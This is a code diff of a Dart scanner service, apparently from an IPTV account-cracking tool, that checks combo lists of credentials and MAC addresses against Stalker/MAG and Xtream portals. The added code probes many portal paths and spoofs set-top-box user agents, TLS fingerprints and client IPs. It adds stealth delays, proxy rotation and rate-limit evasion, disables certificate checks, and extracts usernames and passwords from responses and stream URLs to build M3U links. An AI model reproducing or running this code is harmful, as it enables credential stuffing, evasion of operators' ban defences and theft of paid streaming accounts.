+      final out = (result.stdout as String);
+      final sepIdx = out.lastIndexOf('\n__HTTP_CODE__:');
+      if (sepIdx < 0) return (null, null);
+      // '\n__HTTP_CODE__:' = 15 chars → +15 pour sauter sur les chiffres du code
+      final statusCode = int.tryParse(out.substring(sepIdx + 15).trim()) ?? 0;
+      final body = out.substring(0, sepIdx);
+      _noteSlow(false);
+      return (body.isEmpty ? null : body, statusCode > 0 ? statusCode : null);
+    } catch (e) {
+      _noteSlow(true);
+      return (null, null);
+    }
+  }
+
+  /// Fallback HTTP via Dio (SSL ignoré) — dernier recours si curl.exe absent.
+  Future<(String?, int?)> _getWithHttp(String url, Map<String, String> headers,
+      {int baseTimeout = 10}) async {
+    try {
+      final t = Duration(seconds: _adaptiveTimeout(baseTimeout));
+      final dio = Dio(BaseOptions(
+        connectTimeout: t,
+        receiveTimeout: t,
+        validateStatus: (_) => true,
+        followRedirects: true,
+      ));
+      (dio.httpClientAdapter as IOHttpClientAdapter).createHttpClient = () {
+        final client = HttpClient()..badCertificateCallback = (_, __, ___) => true;
+        return client;
+      };
+      dio.options.headers.addAll(headers);
+      final response = await dio.get(url);
+      _noteSlow(false);
+      final body = response.data is String
+          ? response.data as String
+          : response.data?.toString();
+      return (body, response.statusCode);
+    } catch (_) {
+      _noteSlow(true);
+      return (null, null);
+    }
+  }
+
   /// GET pour le Handshake MAG via flutter_curl (empreinte TLS libcurl).
-  /// C'est ce qui débloque les portails qui filtrent l'empreinte TLS de Dart.
+  /// Sur Desktop : utilise curl.exe (même fingerprint libcurl) ; si absent → Dio.
   Future<(String?, int?)> _getWithCurl(String url, Map<String, String> headers,
       {int baseTimeout = 10, Map<String, String>? proxy}) async {
+    if (!_curlSupported) {
+      // curl.exe disponible (ou pas encore testé) : on tente
+      if (_curlExeAvailable != false) {
+        final res = await _getWithCurlExe(url, headers, baseTimeout: baseTimeout, proxy: proxy);
+        if (_curlExeAvailable == true) return res;
+      }
+      // curl.exe absent : fallback Dio
+      return _getWithHttp(url, headers, baseTimeout: baseTimeout);
+    }
     try {
       final client = await _getCurl();
       final t = Duration(seconds: _adaptiveTimeout(baseTimeout));
@@ -328,8 +777,24 @@ class ScannerService {
     return RegExp(r'^([0-9A-F]{2}:){5}[0-9A-F]{2}$').hasMatch(m);
   }
 
-  Future<Map<String, dynamic>> checkAccount(String server, String combo, String type, Map<String, String>? proxy) async {
+  Future<Map<String, dynamic>> checkAccount(String server, String combo, String type, Map<String, String>? proxy, {String? portalEndpoint, String? forcedUaName}) async {
+    // ── Mode Stealth : délai inter-MAC ───────────────────────────────────────
+    if (stealthMode && stealthDelayMs > 0) {
+      final jitter = stealthJitterMs > 0 ? _rnd.nextInt(stealthJitterMs) : 0;
+      await Future.delayed(Duration(milliseconds: stealthDelayMs + jitter));
+    }
+
     final c = combo.trim();
+
+    // Ignorer les hôtes déjà bannis dans cette session (seulement sans proxy : avec proxy, l'IP est différente)
+    if (proxy == null) {
+      try {
+        final host = Uri.parse(server.startsWith('http') ? server : 'http://$server').host;
+        if (host.isNotEmpty && _sessionBannedHosts.contains(host)) {
+          return {'valid': false, 'responseCode': 'BAN_IP', 'reason': 'Hôte banni (session)'};
+        }
+      } catch (_) {}
+    }
 
     // Détection automatique FIABLE basée sur le format du combo :
     // un MAC → MAG, sinon user:pass → Xtream (repli M3U en mode universal).
@@ -339,22 +804,59 @@ class ScannerService {
     }
 
     if (effectiveType == 'mag') {
-      return await _checkMac(server, c, proxy);
+      return await _checkMac(server, c, proxy, portalEndpoint: portalEndpoint, forcedUaName: forcedUaName);
     }
 
-    final parts = c.split(':');
+    // ── Parseur multi-format de combo Xtream (façon Red_Bleu) ──────────────
+    // Formats supportés (en plus de user:pass classique) :
+    //   server|user:pass         → serveur dans le combo
+    //   user:pass@server:port    → serveur après le @
+    //   server:port:user:pass    → 4 segments, 2ème = port numérique
+    String effectiveServer = server;
+    String workingCombo = c;
+
+    if (!_looksLikeMac(c)) {
+      if (c.contains('|')) {
+        final pipeIdx = c.indexOf('|');
+        final embeddedServer = c.substring(0, pipeIdx).trim();
+        final rest = c.substring(pipeIdx + 1).trim();
+        if (embeddedServer.isNotEmpty && rest.contains(':')) {
+          effectiveServer = embeddedServer;
+          workingCombo = rest;
+        }
+      } else if (c.contains('@')) {
+        final atIdx = c.lastIndexOf('@');
+        final userpass = c.substring(0, atIdx).trim();
+        final embeddedServer = c.substring(atIdx + 1).trim();
+        if (embeddedServer.isNotEmpty && userpass.contains(':')) {
+          effectiveServer = embeddedServer;
+          workingCombo = userpass;
+        }
+      } else {
+        final p = c.split(':');
+        if (p.length >= 4) {
+          final maybePort = int.tryParse(p[1]);
+          if (maybePort != null && maybePort > 0 && maybePort < 65536) {
+            effectiveServer = '${p[0]}:${p[1]}';
+            workingCombo = p.sublist(2).join(':');
+          }
+        }
+      }
+    }
+
+    final parts = workingCombo.split(':');
     if (parts.length < 2) return {'valid': false, 'responseCode': 'Format invalide'};
     final user = parts[0];
     final pass = parts.sublist(1).join(':');
 
     if (effectiveType == 'm3u') {
-      return await _checkM3U(server, user, pass, proxy);
+      return await _checkM3U(effectiveServer, user, pass, proxy);
     }
 
-    final xt = await _checkXtream(server, user, pass, proxy);
+    final xt = await _checkXtream(effectiveServer, user, pass, proxy);
     // En mode universal : si Xtream échoue, on tente le M3U en secours.
     if (type == 'universal' && xt['valid'] != true) {
-      final m3u = await _checkM3U(server, user, pass, proxy);
+      final m3u = await _checkM3U(effectiveServer, user, pass, proxy);
       if (m3u['valid'] == true) return m3u;
     }
     return xt;
@@ -424,6 +926,43 @@ class ScannerService {
       '$base/c/server/load.php',
       '$base/server/load.php',
       '$base/stalker_portal/server/load.php',
+      // Chemins supplémentaires (from proto v5.0.6)
+      '$base/stalker_u.php',
+      '$base/BoSSxxxx/portal.php',
+      '$base/magaccess/portal.php',
+      '$base/portalcc.php',
+      '$base/bs.mag.portal.php',
+      '$base/magportal/portal.php',
+      '$base/maglove/portal.php',
+      '$base/tek/server/load.php',
+      '$base/emu/server/load.php',
+      '$base/emu2/server/load.php',
+      '$base/portalott.php',
+      '$base/ghandi_portal/server/load.php',
+      '$base/ghandi_portal/portal.php',
+      '$base/lp/portal.php',
+      '$base/magLoad.php',
+      '$base/ministra/portal.php',
+      '$base/portalstb/portal.php',
+      '$base/portalmega.php',
+      '$base/rmxportal/portal.php',
+      '$base/powerfull/portal.php',
+      '$base/korisnici/server/load.php',
+      '$base/nettvmag/portal.php',
+      '$base/cmdforex/portal.php',
+      '$base/k/portal.php',
+      '$base/p/portal.php',
+      '$base/cp/server/load.php',
+      '$base/extraportal.php',
+      '$base/Link_Ok/portal.php',
+      '$base/delko/portal.php',
+      '$base/delko/server/load.php',
+      '$base/bStream/portal.php',
+      '$base/bStream/server/load.php',
+      '$base/blowportal/portal.php',
+      '$base/client/portal.php',
+      '$base/server/move.php',
+      '$base/xyc/server/load.php',
     ];
 
     // Si l'URL ne precise AUCUN port (donc port 80 par defaut), on tente
@@ -558,7 +1097,7 @@ class ScannerService {
   }
 
   // --- MAG SCANNER : TEST DE MULTIPLES MÉTHODES (UA + Modèle MAG + Curl) ---
-  Future<Map<String, dynamic>> _checkMac(String server, String mac, Map<String, String>? proxy) async {
+  Future<Map<String, dynamic>> _checkMac(String server, String mac, Map<String, String>? proxy, {String? portalEndpoint, String? forcedUaName}) async {
     // Tout passe par flutter_curl (handshake ET post-token) : beaucoup de
     // portails bloquent l'empreinte TLS de Dio, ce qui faisait echouer le
     // account_info apres un token pourtant valide (0 hit sur des MACs valides).
@@ -574,44 +1113,206 @@ class ScannerService {
     final portalBase = portal['portalBase']!;
     final serv = portal['serv']!;
     final ip = _randomFrenchIp();
-    final endpoints = _magEndpointCandidates(server);
+
+    // Respecter le cooldown anti-ban avant tout handshake sur ce serveur
+    // Cooldown anti-ban uniquement sans proxy (en mode proxy, chaque compte a une IP distincte)
+    if (proxy == null && await _waitCooldown(portalBase)) {
+      return {'valid': false, 'reason': 'Cooldown anti-ban (rate-limit actif)', 'responseCode': 'BAN_IP'};
+    }
+
+    // Si un endpoint est forcé manuellement, ne tester que celui-là
+    final endpoints = portalEndpoint != null
+        ? ['$portalBase$portalEndpoint']
+        : _magEndpointCandidates(server);
     print('[SHAMMA] MAG $macDecode : ${endpoints.length} chemins a tester -> $endpoints');
 
     String? token;
     String? successMethod;
     String? successModel;
+    int _lastHandshakeCode = 0; // dernier code HTTP reçu (pour remplacer "NO TOKEN")
 
-    final methods = [
+    final allMethods = [
       {'name': 'MAG200', 'ua': 'Mozilla/5.0 (QtEmbedded; U; Linux; C) AppleWebKit/533.3 (KHTML, like Gecko) MAG200 stbapp ver: 2 rev: 250 Safari/533.3', 'model': 'MAG200'},
       {'name': 'MAG250', 'ua': 'Mozilla/5.0 (QtEmbedded; U; Linux; C) AppleWebKit/533.3 (KHTML, like Gecko) MAG250 stbapp ver: 4 rev: 1612 Mobile Safari/533.3', 'model': 'MAG250'},
       {'name': 'MAG254', 'ua': 'Mozilla/5.0 (QtEmbedded; U; Linux; C) AppleWebKit/533.3 (KHTML, like Gecko) MAG254 stbapp ver: 4 rev: 1412 Mobile Safari/533.3', 'model': 'MAG254'},
       {'name': 'MAG270', 'ua': 'Mozilla/5.0 (QtEmbedded; U; Linux; C) AppleWebKit/533.3 (KHTML, like Gecko) MAG270 stbapp ver: 2 rev: 250 Safari/533.3', 'model': 'MAG270'},
+      {'name': 'MAG322', 'ua': 'Mozilla/5.0 (QtEmbedded; U; Linux; C) AppleWebKit/533.3 (KHTML, like Gecko) MAG322 stbapp ver: 4 rev: 1721 Mobile Safari/533.3', 'model': 'MAG322'},
+      {'name': 'MAG349', 'ua': 'Mozilla/5.0 (Linux; Android 9; MAG349) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/83.0.4103.106 Mobile Safari/537.36', 'model': 'MAG349'},
       {'name': 'CF/Safari', 'ua': 'Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/16.1 Safari/605.1.15', 'model': 'MAG250'},
+      {'name': 'Chr.45', 'ua': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/45.0.2454.101 Safari/537.36', 'model': 'MAG250'},
+      {'name': 'Chr.120', 'ua': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36', 'model': 'MAG250'},
       {'name': 'VLC', 'ua': 'VLC/3.0.21 LibVLC/3.0.21', 'model': 'MAG250'},
+      {'name': 'Formuler', 'ua': 'Mozilla/5.0 (Linux; Android 9; Formuler Z10 Pro) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/83.0.4103.106 Mobile Safari/537.36', 'model': 'Formuler Z10 Pro'},
     ];
+    // Si un UA est forcé, on ne teste que celui-là (scan plus rapide)
+    // Sinon, si un UA a été validé par le test source pour ce serveur → le mettre en tête
+    List<Map<String, String>> methods;
+    if (forcedUaName != null) {
+      methods = allMethods.where((m) => m['name'] == forcedUaName).toList();
+    } else {
+      final savedUaName = _bestUaByServer[portal['serv']!];
+      if (savedUaName != null) {
+        final preferred = allMethods.where((m) => m['name'] == savedUaName).toList();
+        final rest = allMethods.where((m) => m['name'] != savedUaName).toList();
+        methods = [...preferred, ...rest];
+      } else {
+        methods = allMethods;
+      }
+    }
 
-    // On essaie chaque chemin de portail candidat, et pour chacun les
-    // differentes empreintes STB, jusqu'a obtenir un token.
-    for (final endpoint in endpoints) {
-      for (final method in methods) {
+    // ── Phase 1 : batch parallèle sur les N premiers endpoints ─────────────
+    // Les 5 chemins les plus courants (~90 % des serveurs réels) sont testés
+    // simultanément avec le premier UA de la liste pour trouver le bon chemin
+    // en un seul aller-réseau. Si l'un répond avec un token, on arrête.
+    // En mode proxy : IP distinctes → tester plus d'endpoints en parallèle ne coûte rien.
+    final batchSize = (portalEndpoint != null) ? 1 : (proxy != null ? 7 : 3);
+    final batchEndpoints = endpoints.take(batchSize).toList();
+    final firstMethod = methods.first;
+
+    if (token == null) {
+      final batchResults = await Future.wait(
+        batchEndpoints.map((ep) async {
+          final url = '$ep?type=stb&action=handshake&token=&prehash=0&JsHttpRequest=1-xml';
+          final hdrs = _getMagHeaders(ep, serv, firstMethod['ua']!, macDecode, ids['adid']!, ip, '');
+          try {
+            final (body, statusCode) = await _getWithCurl(url, hdrs, proxy: proxy);
+            print('[SHAMMA] [batch] handshake ${firstMethod['name']} @ $ep -> $statusCode');
+            if (statusCode == 200 && body != null) {
+              String? t;
+              try { t = jsonDecode(body)['js']?['token']?.toString(); } catch (_) {
+                final m = RegExp(r'"token"\s*:\s*"([^"]+)"').firstMatch(body);
+                if (m != null) t = m.group(1);
+              }
+              if (t != null && t != 'null' && t.isNotEmpty) {
+                return {'endpoint': ep, 'token': t, 'method': firstMethod['name'], 'model': firstMethod['model']};
+              }
+            }
+            return {'endpoint': ep, 'status': statusCode};
+          } catch (_) {
+            return {'endpoint': ep, 'status': -1};
+          }
+        }),
+      );
+
+      final batch403Endpoints = <String>[];
+      bool batch429 = false;
+      for (final r in batchResults) {
+        if (r['token'] != null) {
+          token = r['token'] as String;
+          hostEndpoint = r['endpoint'] as String;
+          successMethod = r['method'] as String;
+          successModel = r['model'] as String;
+          print('[SHAMMA] TOKEN OK [batch] via $successMethod @ $hostEndpoint');
+          break;
+        }
+        final sc = r['status'] as int? ?? 0;
+        if (sc > 0) _lastHandshakeCode = sc;
+        if (sc == 429 || sc == 503) { if (proxy == null) _note429(portalBase); batch429 = true; }
+        if (sc == 403) batch403Endpoints.add(r['endpoint'] as String);
+      }
+      // Serveur rate-limit → arrêter immédiatement ce MAC
+      if (token == null && batch429) {
+        return {'valid': false, 'reason': 'Rate-limit (HTTP 429/503)', 'responseCode': 'BAN_IP'};
+      }
+
+      // Retry 403 du batch sans IP spoofing
+      if (token == null && batch403Endpoints.isNotEmpty) {
+        final strippedHdrs = Map<String, String>.from(
+            _getMagHeaders(batch403Endpoints.first, serv, firstMethod['ua']!, macDecode, ids['adid']!, ip, ''))
+          ..remove('X-Forwarded-For')
+          ..remove('X-Real-IP')
+          ..remove('CF-Connecting-IP')
+          ..remove('X-Originating-IP')
+          ..remove('X-Forwarded-Host')
+          ..remove('X-Forwarded-Proto');
+        for (final ep403 in batch403Endpoints) {
+          final url403 = '$ep403?type=stb&action=handshake&token=&prehash=0&JsHttpRequest=1-xml';
+          try {
+            final (b403, s403) = await _getWithCurl(url403, strippedHdrs, proxy: proxy);
+            print('[SHAMMA] 403-retry batch stripped @ $ep403 -> $s403');
+            if ((s403 ?? 0) > 0) _lastHandshakeCode = s403!;
+            if (s403 == 200 && b403 != null) {
+              String? t;
+              try { t = jsonDecode(b403)['js']?['token']?.toString(); } catch (_) {
+                final m = RegExp(r'"token"\s*:\s*"([^"]+)"').firstMatch(b403);
+                if (m != null) t = m.group(1);
+              }
+              if (t != null && t != 'null' && t.isNotEmpty) {
+                token = t;
+                hostEndpoint = ep403;
+                successMethod = firstMethod['name'];
+                successModel = firstMethod['model'];
+                print('[SHAMMA] TOKEN OK [403-retry batch] @ $ep403');
+                break;
+              }
+            }
+          } catch (_) {}
+        }
+      }
+    }
+
+    // ── Phase 2 : séquentiel sur les endpoints restants × tous les UA ───────
+    // Seulement si le batch n'a pas trouvé de token.
+    final remainingEndpoints = token != null ? <String>[] : endpoints.skip(batchSize).toList();
+    // Réessayer aussi les endpoints du batch avec les UA alternatifs si échec
+    final phase2Endpoints = token != null
+        ? <String>[]
+        : [...batchEndpoints, ...remainingEndpoints];
+
+    for (final endpoint in phase2Endpoints) {
+      // Sauter le premier UA sur les batchEndpoints (déjà testé en phase 1)
+      final startIdx = batchEndpoints.contains(endpoint) ? 1 : 0;
+      final methodsToTry = methods.skip(startIdx).toList();
+
+      for (final method in methodsToTry) {
+        // Délai anti-ban : inutile en mode proxy (chaque requête vient d'une IP différente)
+        if (antiBan && proxy == null) await Future.delayed(const Duration(milliseconds: 50));
+        // Vérifier à chaque itération si un cooldown a été déclenché (sans proxy uniquement)
+        if (proxy == null && await _waitCooldown(portalBase)) {
+          return {'valid': false, 'reason': 'Cooldown anti-ban (rate-limit actif)', 'responseCode': 'BAN_IP'};
+        }
+
         final handshakeUrl = '$endpoint?type=stb&action=handshake&token=&prehash=0&JsHttpRequest=1-xml';
         final handshakeHeaders = _getMagHeaders(endpoint, serv, method['ua']!, macDecode, ids['adid']!, ip, '');
 
         try {
-          // 🚀 ON UTILISE FLUTTER CURL POUR LE HANDSHAKE (empreinte TLS Python)
           final (body, statusCode) = await _getWithCurl(handshakeUrl, handshakeHeaders, proxy: proxy);
           print('[SHAMMA] handshake ${method['name']} @ $endpoint -> status $statusCode');
+          if ((statusCode ?? 0) > 0) _lastHandshakeCode = statusCode!;
 
-          // Mauvais chemin de portail : inutile d'essayer les autres UA, on
-          // passe directement au candidat suivant.
           if (statusCode == 404) break;
+          // 429/503 → enregistrer le rate-limit et arrêter immédiatement
+          if (statusCode == 429 || statusCode == 503) {
+            if (proxy == null) _note429(portalBase); // mode proxy : IP différente, pas de ban global
+            break;
+          }
 
-          if (statusCode == 200 && body != null) {
+          // ── Retry 403 sans IP spoofing ──────────────────────────────────────
+          // Certains WAF/portails bloquent X-Forwarded-For aléatoire mais laissent
+          // passer la requête directe avec headers minimaux.
+          String? activeBody = body;
+          int? activeStatus = statusCode;
+          if (statusCode == 403) {
+            final strippedHeaders = Map<String, String>.from(handshakeHeaders)
+              ..remove('X-Forwarded-For')
+              ..remove('X-Real-IP')
+              ..remove('CF-Connecting-IP')
+              ..remove('X-Originating-IP')
+              ..remove('X-Forwarded-Host')
+              ..remove('X-Forwarded-Proto');
+            final (body2, statusCode2) = await _getWithCurl(handshakeUrl, strippedHeaders, proxy: proxy);
+            print('[SHAMMA] 403-retry stripped @ $endpoint -> $statusCode2');
+            if ((statusCode2 ?? 0) > 0) _lastHandshakeCode = statusCode2!;
+            activeBody = body2;
+            activeStatus = statusCode2;
+          }
+
+          if (activeStatus == 200 && activeBody != null) {
             try {
-              final data = jsonDecode(body);
+              final data = jsonDecode(activeBody);
               token = data['js']?['token']?.toString();
             } catch (_) {
-              final match = RegExp(r'"token"\s*:\s*"([^"]+)"').firstMatch(body);
+              final match = RegExp(r'"token"\s*:\s*"([^"]+)"').firstMatch(activeBody);
               if (match != null) token = match.group(1);
             }
 
@@ -624,22 +1325,54 @@ class ScannerService {
             }
           }
         } catch (_) {
-          // Endpoint injoignable (port ferme / timeout) : inutile de tester
-          // les autres empreintes dessus, on passe au candidat suivant.
           break;
         }
       }
       if (token != null && token != 'null' && token.isNotEmpty) break;
+      // Sortir aussi si le serveur rate-limite (eviter le pilonnage)
+      if (_lastHandshakeCode == 429 || _lastHandshakeCode == 503) break;
     }
 
     if (token == null || token == 'null' || successMethod == null || successModel == null) {
       print('[SHAMMA] AUCUN TOKEN pour $macDecode (tous les chemins ont echoue)');
-      return {'valid': false, 'reason': 'Aucune méthode n\'a fonctionné (No Token)', 'responseCode': '404 (No Token)'};
+      if (_banCodes.contains(_lastHandshakeCode)) {
+        if (proxy == null) {
+          try {
+            final bannedHost = Uri.parse(server.startsWith('http') ? server : 'http://$server').host;
+            if (bannedHost.isNotEmpty) _sessionBannedHosts.add(bannedHost);
+          } catch (_) {}
+        }
+        return {'valid': false, 'reason': 'IP bloquée au handshake (HTTP $_lastHandshakeCode)', 'responseCode': 'BAN_IP'};
+      }
+      final failCode = _lastHandshakeCode > 0 ? _lastHandshakeCode.toString() : 'FAIL';
+      return {'valid': false, 'reason': 'Handshake échoué — aucun token obtenu', 'responseCode': failCode};
     }
 
-    final stbHeaders = _getMagHeaders(hostEndpoint, serv, 
-        methods.firstWhere((m) => m['name'] == successMethod)['ua']!, 
+    final stbHeaders = _getMagHeaders(hostEndpoint, serv,
+        methods.firstWhere((m) => m['name'] == successMethod)['ua']!,
         macDecode, ids['adid']!, ip, token);
+
+    // Étape get_profile (protocole Stalker standard).
+    // Certains portails stricts refusent account_info sans cette étape.
+    // On tente uniquement la variante principale avec un timeout court (3s) ;
+    // si elle timeout ou échoue on continue quand même (best-effort).
+    final sn = ids['sn_cut']!;
+    final devId = ids['device1']!;
+    final sig = ids['signature']!;
+    final ts = (DateTime.now().millisecondsSinceEpoch ~/ 1000).toString();
+    try {
+      final profileUrl =
+          '$hostEndpoint?type=stb&action=get_profile&hd=1&num_banks=2&sn=$sn&stb_type=${successModel!}&image_version=218&auth_second_step=1&hw_version=1.7-BD-00&not_valid_token=0&hw_version_2=$devId&timestamp=$ts&api_signature=262&prehash=$sig&JsHttpRequest=1-xml';
+      final (_, pSt) = await _getWithCurl(profileUrl, stbHeaders, proxy: proxy)
+          .timeout(const Duration(seconds: 3), onTimeout: () => (null, null));
+      print('[SHAMMA] get_profile -> $pSt');
+      // Si la variante principale échoue, essayer la variante minimale
+      if (pSt != 200) {
+        final fallbackUrl = '$hostEndpoint?type=stb&action=get_profile&sn=$sn&JsHttpRequest=1-xml';
+        await _getWithCurl(fallbackUrl, stbHeaders, proxy: proxy)
+            .timeout(const Duration(seconds: 2), onTimeout: () => (null, null));
+      }
+    } catch (_) {}
 
     try {
       final accountUrl = '$hostEndpoint?type=account_info&action=get_main_info&JsHttpRequest=1-xml';
@@ -649,8 +1382,34 @@ class ScannerService {
       if (accBody == null) {
         return {'valid': false, 'reason': 'Erreur réseau', 'responseCode': 'ERROR'};
       }
-      if (_banCodes.contains(accStatus) || accBody.contains('Blocked')) {
-        return {'valid': false, 'responseCode': 'BAN', 'reason': 'IP Blocked'};
+      // BAN_IP : le serveur/WAF bloque notre IP (code HTTP de blocage)
+      if (_banCodes.contains(accStatus)) {
+        if (proxy == null) {
+          try {
+            final bh = Uri.parse(server.startsWith('http') ? server : 'http://$server').host;
+            if (bh.isNotEmpty) _sessionBannedHosts.add(bh);
+          } catch (_) {}
+        }
+        return {'valid': false, 'responseCode': 'BAN_IP', 'reason': 'IP bloquée (HTTP $accStatus)'};
+      }
+      // BAN_MAC : HTTP 200 mais le serveur signale que cette MAC est bannie
+      // On vérifie le champ status dans le JSON plutôt que "Blocked" n'importe où dans le corps
+      bool _isMacBlocked = false;
+      try {
+        final _d = jsonDecode(accBody);
+        final _js = _d is Map ? (_d['js'] ?? _d) : null;
+        if (_js is Map) {
+          final st = _js['status']?.toString().toLowerCase() ?? '';
+          _isMacBlocked = st == 'blocked' || st == 'banned' || st == 'disabled';
+        }
+      } catch (_) {}
+      if (!_isMacBlocked && accBody.contains('Blocked') && !accBody.contains('"status"')) {
+        // Corps brut contient "Blocked" sans structure JSON claire → BAN_IP probable
+        _isMacBlocked = false;
+        return {'valid': false, 'responseCode': 'BAN_IP', 'reason': 'IP bloquée (réponse Blocked)'};
+      }
+      if (_isMacBlocked) {
+        return {'valid': false, 'responseCode': 'BAN_MAC', 'reason': 'MAC bannie sur ce serveur'};
       }
 
       dynamic accountJs;
@@ -660,7 +1419,7 @@ class ScannerService {
       } catch (_) {}
 
       if (accountJs is! Map) {
-        return {'valid': false, 'reason': 'No account info', 'responseCode': '$accStatus (No Account)'};
+        return {'valid': false, 'reason': 'No account info', 'responseCode': '$accStatus'};
       }
 
       String expires = _extractExpiryFromJs(accountJs) ?? 'Inconnu';
@@ -770,7 +1529,7 @@ class ScannerService {
         } catch (_) {}
       }
 
-      final fluxUrl = (realCmd ?? '').replaceAll('ffmpeg ', '').replaceAll('ffmpeg', '').trim();
+      final fluxUrl = _parseMagCmd(realCmd ?? '');
       String fluxStatus = 'N/A';
       if (fluxUrl.isNotEmpty) {
         try {
@@ -784,15 +1543,67 @@ class ScannerService {
       String? userVal;
       String? passVal;
       try {
-        for (final uk in ['login', 'username', 'user', 'name']) {
-          final v = (accountJs[uk] ?? '').toString().trim();
-          if (v.isNotEmpty && v != 'null' && v != '0') { userVal = v; break; }
+        // Cherche dans accountJs ET ses sous-objets connus (panneaux Xtream
+        // comme panel-infinity stockent les credentials dans un nœud séparé).
+        final mapsToSearch = <dynamic>[accountJs];
+        for (final sub in ['xtream', 'xtream_info', 'api', 'account', 'credentials', 'info', 'data', 'user_info']) {
+          final obj = accountJs[sub];
+          if (obj is Map) mapsToSearch.add(obj);
         }
-        for (final pk in ['password', 'pass', 'passwd', 'pwd']) {
-          final v = (accountJs[pk] ?? '').toString().trim();
-          if (v.isNotEmpty && v != 'null' && v != '0') { passVal = v; break; }
+        for (final map in mapsToSearch) {
+          if (map is! Map) continue;
+          for (final uk in ['login', 'username', 'user', 'name', 'xtream_login', 'xtream_user', 'api_login', 'xmltv_login', 'api_user']) {
+            final v = (map[uk] ?? '').toString().trim();
+            if (v.isNotEmpty && v != 'null' && v != '0') { userVal = v; break; }
+          }
+          if (userVal != null) break;
+        }
+        for (final map in mapsToSearch) {
+          if (map is! Map) continue;
+          for (final pk in ['password', 'pass', 'passwd', 'pwd', 'xtream_password', 'xtream_pass', 'api_password', 'api_pass', 'xmltv_pass']) {
+            final v = (map[pk] ?? '').toString().trim();
+            if (v.isNotEmpty && v != 'null' && v != '0') { passVal = v; break; }
+          }
+          if (passVal != null) break;
         }
       } catch (_) {}
+
+      // Fallback : get_profile contient parfois les credentials Xtream
+      // quand get_main_info ne les expose pas.
+      if (userVal == null || passVal == null) {
+        try {
+          final profileUrl = '$hostEndpoint?type=stb&action=get_profile&auth_second_step=1&JsHttpRequest=1-xml';
+          final (profileBody, profileSt) = await _getWithCurl(profileUrl, stbHeaders, proxy: proxy);
+          if (profileSt == 200 && profileBody != null) {
+            dynamic profileJs;
+            try {
+              final d = jsonDecode(profileBody);
+              profileJs = d is Map ? (d['js'] ?? d) : null;
+            } catch (_) {}
+            if (profileJs is Map) {
+              final pMaps = <dynamic>[profileJs];
+              for (final sub in ['xtream', 'xtream_info', 'api', 'account', 'credentials', 'info', 'data', 'user_info']) {
+                final obj = profileJs[sub];
+                if (obj is Map) pMaps.add(obj);
+              }
+              for (final map in pMaps) {
+                if (map is! Map || userVal != null) continue;
+                for (final uk in ['login', 'username', 'user', 'name', 'xtream_login', 'xtream_user', 'api_login']) {
+                  final v = (map[uk] ?? '').toString().trim();
+                  if (v.isNotEmpty && v != 'null' && v != '0') { userVal = v; break; }
+                }
+              }
+              for (final map in pMaps) {
+                if (map is! Map || passVal != null) continue;
+                for (final pk in ['password', 'pass', 'passwd', 'pwd', 'xtream_password', 'xtream_pass', 'api_pass']) {
+                  final v = (map[pk] ?? '').toString().trim();
+                  if (v.isNotEmpty && v != 'null' && v != '0') { passVal = v; break; }
+                }
+              }
+            }
+          }
+        } catch (_) {}
+      }
 
       String realUrl = '';
       if (fluxUrl.isNotEmpty) {
@@ -804,18 +1615,97 @@ class ScannerService {
         } catch (_) {}
       }
 
+      // Dernier recours : extraire user/pass depuis le chemin du flux Xtream.
+      // Les panels Xtream-compatibles (panel-infinity, etc.) génèrent des URLs
+      // de la forme  /live/user/pass/id.ts  ou  /user/pass/id.ts.
+      // C'est fiable car le serveur y met les vrais credentials Xtream.
+      if ((userVal == null || passVal == null) && fluxUrl.isNotEmpty) {
+        try {
+          final fu = Uri.parse(fluxUrl);
+          final segs = fu.pathSegments.where((s) => s.isNotEmpty).toList();
+          // /live/user/pass/id  ou  /movie/user/pass/id  ou  /series/user/pass/…
+          if (segs.length >= 3 && ['live', 'movie', 'series', 'timeshift'].contains(segs[0])) {
+            final u = segs[1]; final p = segs[2];
+            if (!RegExp(r'^\d+$').hasMatch(u) && u != 'null') userVal ??= u;
+            if (!RegExp(r'^\d+$').hasMatch(p) && p != 'null') passVal ??= p;
+          }
+          // /user/pass/id  (3 segments, dernier = id numérique ou fichier .ts/.m3u8)
+          else if (segs.length >= 3) {
+            final last = segs.last;
+            final isIdOrFile = RegExp(r'^\d+(\.\w+)?$').hasMatch(last);
+            if (isIdOrFile) {
+              final u = segs[segs.length - 3]; final p = segs[segs.length - 2];
+              if (!RegExp(r'^\d+$').hasMatch(u) && u != 'null') userVal ??= u;
+              if (!RegExp(r'^\d+$').hasMatch(p) && p != 'null') passVal ??= p;
+            }
+          }
+          // Nettoie les extensions résiduelles
+          if (userVal != null && userVal!.contains('.')) userVal = userVal!.split('.').first;
+          if (passVal != null && passVal!.contains('.')) passVal = passVal!.split('.').first;
+          print('[SHAMMA] creds depuis flux: user=$userVal pass=$passVal url=$fluxUrl');
+        } catch (_) {}
+      }
+
       String m3uVal = 'No M3U';
       if (userVal != null && passVal != null) {
         final base = realUrl.isNotEmpty ? realUrl : portalBase;
         m3uVal = '$base/get.php?username=$userVal&password=$passVal&type=m3u';
       }
 
+      // En mode proxy, chaque requête arrive d'une IP différente :
+      // le TLD fallback suffit (ip-api.com ne donnerait que l'IP du proxy).
+      final country = proxy != null ? _countryFromTld(portalBase) : await getCountryFromServer(portalBase);
+
+      // Détection version portail depuis /c/version.js (façon Red_Bleu)
+      String portalVersion = '';
+      try {
+        final vDio = _getDio(proxy);
+        vDio.options.connectTimeout = const Duration(seconds: 3);
+        vDio.options.receiveTimeout = const Duration(seconds: 3);
+        final vr = await vDio.get('$portalBase/c/version.js');
+        if (vr.statusCode == 200) {
+          final vb = vr.data.toString();
+          final m1 = RegExp(r'"version"\s*:\s*"([^"]+)"').firstMatch(vb);
+          portalVersion = m1?.group(1) ?? '';
+          if (portalVersion.isEmpty) {
+            // Fallback : version = "5.0.0" ou version = '5.0.0' → capture chiffres/points
+            final m2 = RegExp(r'version\s*=\s*["\x27]([0-9][0-9._\-a-zA-Z]{0,28})["\x27]').firstMatch(vb);
+            portalVersion = m2?.group(1) ?? '';
+          }
+        }
+      } catch (_) {}
+
+      // Détection nom/marque du panneau via get_panel_info
+      String panelName = '';
